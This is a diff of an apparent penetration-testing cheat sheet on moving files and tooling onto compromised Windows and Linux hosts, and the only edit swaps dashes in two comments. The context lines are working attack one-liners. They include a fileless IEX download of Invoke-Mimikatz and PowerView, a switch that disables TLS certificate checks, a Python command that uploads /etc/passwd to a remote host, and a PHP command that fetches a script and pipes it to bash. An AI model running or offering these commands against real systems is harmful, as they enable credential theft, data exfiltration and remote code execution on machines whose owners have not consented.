@@ -29,7 +29,7 @@ Get-FileHash C:\Users\Public\id_rsa -Algorithm md5              # verify
 IEX (New-Object Net.WebClient).DownloadString('https://.../Invoke-Mimikatz.ps1')      # fileless
 (New-Object Net.WebClient).DownloadString('https://...') | IEX                        # pipeline form
 
-# Invoke-WebRequest (PS 3.0+, aliases: iwr, curl, wget) — slower than WebClient
+# Invoke-WebRequest (PS 3.0+, aliases: iwr, curl, wget) - slower than WebClient
 Invoke-WebRequest https://.../PowerView.ps1 -OutFile PowerView.ps1
 Invoke-WebRequest https://<ip>/PowerView.ps1 -UseBasicParsing | IEX   # fixes "IE engine not available" error
 [System.Net.ServicePointManager]::ServerCertificateValidationCallback = {$true}   # bypass untrusted SSL/TLS cert error
@@ -129,7 +129,7 @@ python2.7 -c 'import urllib;urllib.urlretrieve("https://.../LinEnum.sh", "LinEnu
 python3 -c 'import urllib.request;urllib.request.urlretrieve("https://.../LinEnum.sh", "LinEnum.sh")'
 python3 -c 'import requests;requests.post("http://192.168.49.128:8000/upload",files={"files":open("/etc/passwd","rb")})'
 
-# PHP (used by ~77% of websites with known server-side language — very likely to be present on a compromised web server)
+# PHP (used by ~77% of websites with known server-side language - very likely to be present on a compromised web server)
 php -r '$file = file_get_contents("https://.../LinEnum.sh"); file_put_contents("LinEnum.sh",$file);'
 php -r '$lines = @file("https://.../LinEnum.sh"); foreach ($lines as $line_num => $line) { echo $line; }' | bash
 
